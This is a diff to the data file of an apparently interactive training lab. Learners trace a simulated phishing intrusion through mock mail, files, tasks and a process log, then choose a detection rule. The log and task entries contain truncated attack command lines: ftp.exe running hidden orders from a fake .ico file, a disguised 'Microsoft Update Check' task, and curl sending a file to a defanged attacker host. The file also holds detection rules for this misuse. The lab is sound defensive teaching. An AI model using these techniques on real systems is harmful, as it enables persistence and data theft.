@@ -19,19 +19,19 @@ const log=[
  P(N,'10:15:00',S+'usoclient.exe','usoclient.exe StartScan',V,0,{y:'This one is the real Windows Update. Its father is svchost, and it is where it should be.'}),
  D(N,'11:20:09','printer.office.example','spoolsv.exe',0,{y:'The printer.'}),
  P(O,'11:45:30',S+'cmd.exe','cmd.exe',B,0),
- W(N,'14:11:32','new',U+'Downloads\\NV-683 Request for Bilateral Meeting.zip','mail.exe',1,{y:'She saves the attachment. This is the way in, but the message itself tells you more. Look for it in the mail.'}),
- W(N,'14:12:05','new',DN+'res.ico','explorer.exe',1,{y:'The file comes out of the zip. Go and open it: it is in the Files window.'}),
- P(N,'14:12:41',S+'ftp.exe','ftp.exe -s:res.ico',B,1,{o:'ftp.exe',y:'This is it: a program from the nineties starts, and reads an "icon". You will find both ends of this in the Files window.'}),
- P(N,'14:12:41',S+'cmd.exe','cmd.exe /c more res.ico',S+'ftp.exe',1,{y:'The father is ftp.exe. A program for moving files has opened a command line. Where did it read that order?'}),
- P(N,'14:12:43',S+'schtasks.exe','schtasks.exe /create /tn "Microsoft Update Check" ...',S+'cmd.exe',1,{y:'Somebody creates a task. Look at it in the Tasks window: there you can see what it does.'}),
- P(N,'14:12:44',S+'curl.exe','curl.exe -o err.log https://techtalkhelp[.]com/...',S+'cmd.exe',1,{y:'It asks for orders, and saves them in a file with a boring name. Something comes in here. The question is what goes out.'}),
- D(N,'14:12:44','techtalkhelp[.]com','curl.exe',1,{y:'The address of the attackers. It is a good clue, but it only says who it talked to, and not what left.'}),
- P(N,'14:12:58',S+'tasklist.exe','tasklist.exe',S+'cmd.exe',1,{y:'It looks at which programs are running, to find out which antivirus you have.'}),
- W(N,'14:13:02','new',U+'AppData\\Local\\Temp\\abc.pdf','cmd.exe',1,{y:'A PDF written by a command line. Inside is the list of her folders. A moment later it is gone: look at the next lines.'}),
- P(N,'14:13:09',S+'curl.exe','curl.exe -F file=@abc.pdf https://techtalkhelp[.]com/...',S+'cmd.exe',1,{key:'out'}),
- W(N,'14:13:12','gone',U+'AppData\\Local\\Temp\\abc.pdf','cmd.exe',1,{y:'It deletes the file, so that you do not find it. The line just before says where it went.'}),
- P(N,'14:20:33','C:\\Program Files\\Browser\\browser.exe','browser.exe https://menu.office.example',B,0,{y:'She looks at the menu of the canteen. She has already forgotten the invitation.'}),
- P(N,'14:42:43',S+'cmd.exe','cmd.exe /c curl.exe -o err.log https://techtalkhelp[.]com/...',V,1,{y:'Half an hour later it runs again, and nobody has touched anything. What is waking it up?'}),
+ W(N,'14:11:32','new',U+'Downloads\\NV-683 Request for Bilateral Meeting.zip','mail.exe',1,{y:'She saved the attachment of the message.'}),
+ W(N,'14:12:05','new',DN+'res.ico','explorer.exe',1,{y:'The false icon came out of the zip.'}),
+ P(N,'14:12:41',S+'ftp.exe','ftp.exe -s:res.ico',B,1,{o:'ftp.exe',y:'ftp.exe started, and read its orders from the icon.'}),
+ P(N,'14:12:41',S+'cmd.exe','cmd.exe /c more res.ico',S+'ftp.exe',1,{y:'ftp.exe opened a command line, to run those orders.'}),
+ P(N,'14:12:43',S+'schtasks.exe','schtasks.exe /create /tn "Microsoft Update Check" ...',S+'cmd.exe',1,{y:'It created the task that you have just found.'}),
+ P(N,'14:12:44',S+'curl.exe','curl.exe -o err.log https://techtalkhelp[.]com/...',S+'cmd.exe',1,{y:'It asked the attackers for orders, and saved them on this computer. This comes in, it does not go out.'}),
+ D(N,'14:12:44','techtalkhelp[.]com','curl.exe',1,{y:'The computer asked where the attackers\u2019 website is. Nothing has been sent yet.'}),
+ P(N,'14:12:58',S+'tasklist.exe','tasklist.exe',S+'cmd.exe',1,{y:'It looked at which programs were running here.'}),
+ W(N,'14:13:02','new',U+'AppData\\Local\\Temp\\abc.pdf','cmd.exe',1,{y:'It wrote a PDF with the list of her folders. The file is still on this computer.'}),
+ P(N,'14:13:09',S+'curl.exe','curl.exe -F file=@abc.pdf https://techtalkhelp[.]com/...',S+'cmd.exe',1,{key:'out',y:'It sent the file abc.pdf to the attackers\u2019 website.'}),
+ W(N,'14:13:12','gone',U+'AppData\\Local\\Temp\\abc.pdf','cmd.exe',1,{y:'It deleted the PDF, so that nobody would find it.'}),
+ P(N,'14:20:33','C:\\Program Files\\Browser\\browser.exe','browser.exe https://menu.office.example',B,0,{y:'Nadia looked at the menu of the canteen.'}),
+ P(N,'14:42:43',S+'cmd.exe','cmd.exe /c curl.exe -o err.log https://techtalkhelp[.]com/...',V,1,{y:'The task woke up, and asked for more orders.'}),
 ];
 // what the attacker can change. Each one rewrites the log
 const swap=(l,f)=>l.map(e=>e.a?f({...e}):e),all=(e,a,b)=>{for(const k of['p','c','f','q'])if(e[k])e[k]=e[k].split(a).join(b);return e};
@@ -56,32 +56,41 @@ filter_night_job:
   CommandLine|contains: '\\Jobs\\'
 condition: selection and not filter_night_job
 `},
+ from:'14:05',
  ask:[
-  {id:'in',q:'How did it get in?',hint:'She talked about an invitation. Start with her mail.',app:'mail'},
-  {id:'click',q:'What did she really open?',hint:'In Files, open Downloads and then NV-683. Turn on "Show everything" and look at the document again.',app:'files'},
-  {id:'orders',q:'Where were the orders hidden?',hint:'In the same folder there is a hidden picture. Try to open it. Then open it as text.',app:'files'},
-  {id:'back',q:'How does it come back?',hint:'At 14:42 it ran again by itself. Look in Tasks at what each one runs, and not at its name.',app:'tasks'},
-  {id:'out',q:'What left this computer?',hint:'In the Log, write curl in the search box. One of the lines sends a file.',app:'log'}],
+  {id:'in',app:'mail',q:'Which message brought the attack?',how:'Open the messages. When you know which one it is, press the orange button.',b:'It is this message',ok:'Yes. It comes from outside, it is in a hurry, and it brings a zip.'},
+  {id:'orders',app:'files',q:'Which file gave the orders?',how:'This is what was inside the zip. Open the files and look at what they really are.',b:'It is this file',ok:'Yes. It is called icon, but inside there is a list of orders. The old program ftp.exe read it and obeyed.'},
+  {id:'back',app:'tasks',q:'Which task wakes the attack up?',how:'The attack comes back every half hour. These are the things that the computer does by itself.',b:'It is this task',ok:'Yes. It has a Microsoft name, but it talks to a website that is not Microsoft\u2019s.'},
+  {id:'out',app:'log',q:'Which line shows the theft?',how:'This is what the computer did after she opened the invitation. Open a line to see what it means.',b:'It is this line',ok:'Yes. The list of her folders left this computer 28 seconds after she opened the file.',no:'Not this one. Look for the line in which something goes out.'}],
  mail:[
-  {f:'IT help',s:'The new printer is ready',t:'Mon 16:20',b:['The printer on the second floor works again.','You do not have to install anything.'],y:'It asks for nothing, it has no link and no file. It is only a notice.'},
-  {f:'Canteen',s:'Menu of the week',t:'Mon 17:02',b:['Tuesday: lentils or fish.','Wednesday: rice.'],at:'menu.pdf',y:'It has a file, but it is a real PDF, and it arrives every Monday from the same address.'},
+  {f:'IT help',s:'The new printer is ready',t:'Mon 16:20',b:['The printer on the second floor works again.','You do not have to install anything.'],y:'Not this one. It asks for nothing, it has no link and no file. It is only a notice.'},
+  {f:'Canteen',s:'Menu of the week',t:'Mon 17:02',b:['Tuesday: lentils or fish.','Wednesday: rice.'],at:'menu.pdf',y:'Not this one. It has a file, but it is a real PDF, and it arrives every Monday from the same address.'},
   {f:'Protocol Office',ad:'protocol.office@mail.example',s:'NV-683 Request for Bilateral Meeting',t:'Tue 14:05',b:['Dear Madam,','Please find attached the request for a bilateral meeting. We need your answer today.','With our highest consideration,'],at:'NV-683 Request for Bilateral Meeting.zip',key:'in'},
-  {f:'Omar',s:'Lunch?',t:'Tue 12:40',b:['I am going down at one. Are you coming?'],y:'Omar only wants to have lunch.'},
-  {f:'Travel desk',s:'Your ticket for the 24th',t:'Tue 09:15',b:['Your train is booked. The ticket is in the travel application.'],y:'She asked for that ticket, and the message does not send her anywhere.'}],
- files:{
-  Desktop:[{n:'Holiday.jpg',i:'img',v:'A photo of a beach. It opens as a photo.',y:'It is a real photo.'},{n:'Phone numbers.txt',i:'doc',v:'Reception 100\nIT help 111\nOmar 214',y:'A list of phone numbers.'}],
-  Documents:[{n:'Budget 2027.xlsx',i:'doc',v:'A sheet with numbers. She was working on it this morning.',y:'Her own work, from this morning.'},{n:'Minutes of October.docx',i:'doc',v:'Notes from a meeting.',y:'Notes from a meeting, saved in October.'}],
-  Downloads:[{n:'NV-683',i:'dir',to:'NV-683'},{n:'NV-683 Request for Bilateral Meeting.zip',i:'zip',v:'The attachment of the message. She has already opened it: the content is in the folder NV-683.',y:'It is what the message brought. Go inside the folder NV-683 to see what she opened.'},{n:'menu.pdf',i:'doc',v:'Tuesday: lentils or fish.',y:'A real PDF with the menu.'}],
-  'NV-683':[
-   {n:'Request for Bilateral Meeting.pdf',real:'Request for Bilateral Meeting.pdf.lnk',i:'doc',i2:'link',v:'It has the picture of a document. When she opened it, she only saw: \u201cExplorer was unable to open this file!\u201d',v2:'It is not a document. It is a shortcut, and this is what it opens:',code:'ftp.exe -s:res.ico',key:'click',need:'You are right to suspect this file, but how do you know? Turn on "Show everything" and look at it again.'},
-   {n:'res.ico',hide:1,i:'img',v:'The picture cannot be shown. This file is not a picture.',text:'!more res.ico\n!  ... create the task "Microsoft Update Check"\n!  ... ask for orders at techtalkhelp[.]com\n!  ... show the message "Explorer was unable to open this file!"',key:'orders',need:'A picture that does not open is strange, but it is not proof. Open it as text.'}]},
+  {f:'Omar',s:'Lunch?',t:'Tue 12:40',b:['I am going down at one. Are you coming?'],y:'Not this one. Omar only wants to have lunch.'},
+  {f:'Travel desk',s:'Your ticket for the 24th',t:'Tue 09:15',b:['Your train is booked. The ticket is in the travel application.'],y:'Not this one. She asked for that ticket, and the message does not send her anywhere.'}],
+ files:[
+  {n:'Request for Bilateral Meeting.pdf',i:'doc',v:'It looks like a document, but it is a shortcut. It opens ftp.exe, and tells it to read its orders in another file:',code:'ftp.exe -s:res.ico',y:'Very close. This one only says where the orders are. Look at the name of the file in the command.'},
+  {n:'Programme.txt',i:'doc',v:'10:00 Welcome\n11:00 Meeting\n13:00 Lunch',y:'Not this one. It is only the programme of the visit.'},
+  {n:'res.ico',i:'img',v:'It says that it is an icon, but it is not a picture. Inside there is text:',code:'!more res.ico\n! ... create a task\n! ... ask techtalkhelp[.]com for orders\n! ... show a false error',key:'orders'},
+  {n:'flag.png',i:'img',v:'A small picture of a flag. It opens as a picture.',y:'Not this one. It is a real picture.'}],
  tasks:[
-  {n:'Browser update',w:'Every day at 11:00',r:'C:\\Program Files\\Browser\\update.exe',y:'It runs the updater of the browser, from the folder of the browser.'},
-  {n:'Disk check',w:'Sundays at 03:00',r:S+'defrag.exe C:',y:'A Windows task, and it runs a Windows tool for disks.'},
+  {n:'Browser update',w:'Every day at 11:00',r:'C:\\Program Files\\Browser\\update.exe',y:'Not this one. It runs the updater of the browser, from the folder of the browser.'},
+  {n:'Disk check',w:'Sundays at 03:00',r:S+'defrag.exe C:',y:'Not this one. It is a Windows task, and it runs a Windows tool for disks.'},
   {n:'Microsoft Update Check',w:'Every 30 minutes',r:'cmd.exe /c curl.exe -o err.log https://techtalkhelp[.]com/...',key:'back'},
-  {n:'Sync the clock',w:'Every day at 05:00',r:S+'w32tm.exe /resync',y:'It sets the clock. It does not talk to anybody strange.'},
-  {n:'Antivirus scan',w:'Every day at 13:00',r:'C:\\Program Files\\Guard\\scan.exe /quick',y:'The daily scan. Today it found nothing, by the way.'}],
- done:{in:'The message. It is urgent, it comes from outside, and it brings a zip.',click:'The document was a shortcut, and it opened ftp.exe.',orders:'res.ico is a list of orders. Each line that begins with ! is run by Windows.',back:'A false update task, every thirty minutes.',out:'abc.pdf, with the list of her folders. Three seconds later they deleted it.'}
+  {n:'Sync the clock',w:'Every day at 05:00',r:S+'w32tm.exe /resync',y:'Not this one. It sets the clock. It does not talk to anybody strange.'},
+  {n:'Antivirus scan',w:'Every day at 13:00',r:'C:\\Program Files\\Guard\\scan.exe /quick',y:'Not this one. It is the daily scan of the antivirus.'}],
+ plain:'It rings if ftp.exe opens a file that ends in .ico, or if ftp.exe starts another program.',
+ fix:[
+  {n:'Look for .dat as well',d:'We add the new ending to the list.',bad:'It rings today. But tomorrow the attacker calls his file res.txt, and you are blind again. You are always one step behind.',next:['res.dat','res.txt'],rule:`a:
+  OriginalFileName: 'ftp.exe'
+  CommandLine|contains: ['.ico', '.dat']
+condition: a
+`},
+  {n:'Look for any use of ftp',d:'It does not matter what it does.',bad:'It rings for the attack. But it also rings every night at two, because the file server uses ftp to send a report. In a week, nobody will look at that alarm.',rule:`a:
+  OriginalFileName: 'ftp.exe'
+condition: a
+`},
+  {n:'Look for ftp reading a list of orders',d:'With any name, except the night job that we know.',good:'It rings for the attack, and it is quiet at night. You no longer look at the name, but at what it does. A copy can have another name, and Windows still knows the original one.',rule:null}]
 };
 if(typeof module==='object')module.exports=root.LAB;
 })(typeof window==='object'?window:globalThis);
